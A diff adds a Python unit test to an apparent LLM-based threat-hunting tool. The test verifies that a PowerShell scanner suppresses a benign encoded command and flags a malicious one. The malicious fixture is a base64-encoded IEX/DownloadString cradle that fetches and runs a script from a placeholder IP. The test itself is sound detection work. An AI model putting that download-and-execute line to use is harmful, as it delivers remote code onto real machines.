@@ -418,6 +418,62 @@ class TestLangGraphFramework(unittest.TestCase):
             self.assertLessEqual(ledger.summary()["total_cost_rmb"], 3.0)
             ledger.close()
 
+    def test_7_v6_ps_benign_filter_corroboration_and_5model_routing(self) -> None:
+        # 1. Verify official 5-model routing
+        official_5 = ["glm-5.3-flash", "glm-5.3", "deepseek-v4.1-flash", "hy4", "hy4-flash"]
+        c = CompetitionLLMClient(available_models=official_5)
+        self.assertEqual(c.resolve_for_role("core_hunter"), ("deepseek-v4.1-flash", "none"))
+        self.assertEqual(c.resolve_for_role("critic"), ("glm-5.3", "low"))
+
+        # 2. Verify benign PowerShell -EncodedCommand (even when lowercased in unified.db!)
+        #    is suppressed via log_store original-case fallback, while malicious is flagged + decoded.
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            scen_dir = root / "ps_scen"
+            data_dir = scen_dir / "data" / "DC-01"
+            data_dir.mkdir(parents=True)
+            benign_b64 = base64.b64encode("Get-Process -Name winlogon".encode("utf-16-le")).decode()
+            evil_b64 = base64.b64encode("IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/a.ps1')".encode("utf-16-le")).decode()
+            ecar_lines = [
+                json.dumps({"hostname": "DC-01", "timestamp_ms": 1000, "object": "PROCESS", "action": "CREATE", "properties": {"image_path": "powershell.exe", "command_line": f"powershell.exe -EncodedCommand {benign_b64}"}}),
+                json.dumps({"hostname": "WKS-01", "timestamp_ms": 2000, "object": "PROCESS", "action": "CREATE", "properties": {"image_path": "powershell.exe", "command_line": f"powershell.exe -EncodedCommand {evil_b64}"}}),
+            ]
+            (data_dir / "ecar.json").write_text("\n".join(ecar_lines) + "\n", encoding="utf-8")
+            idx_path = scen_dir / "Label_Index.json"
+            idx_path.write_text(
+                json.dumps(
+                    {
+                        "pr-benign": {"filepath": "data/DC-01/ecar.json", "linenumber": 1},
+                        "pr-evil": {"filepath": "data/DC-01/ecar.json", "linenumber": 2},
+                    }
+                ),
+                encoding="utf-8",
+            )
+            ls = ScenarioLogStore("ps_scen", idx_path, scen_dir / "data")
+
+            db = root / "unified.db"
+            conn = sqlite3.connect(str(db))
+            conn.execute(
+                "CREATE TABLE logs (did TEXT, dhost TEXT, dms INTEGER, dsource TEXT, dkind TEXT, dimg TEXT, dcmd TEXT, dfile TEXT)"
+            )
+            # Store LOWERCASED dcmd to simulate Zircolite unified.db normalization
+            conn.execute(
+                "INSERT INTO logs VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                ("pr-benign", "dc-01", 1000, "ecar", "start", "powershell.exe", f"powershell.exe -encodedcommand {benign_b64.lower()}", ""),
+            )
+            conn.execute(
+                "INSERT INTO logs VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                ("pr-evil", "wks-01", 2000, "ecar", "start", "powershell.exe", f"powershell.exe -encodedcommand {evil_b64.lower()}", ""),
+            )
+            conn.commit()
+            conn.close()
+
+            res = scan_hijack_and_lolbas(db, scope="lolbas", log_store=ls)
+            dids = [h["did"] for h in res["hits"]]
+            self.assertNotIn("pr-benign", dids)
+            self.assertIn("pr-evil", dids)
+            self.assertIn("DownloadString", res["hits"][0].get("decoded_cmd", ""))
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
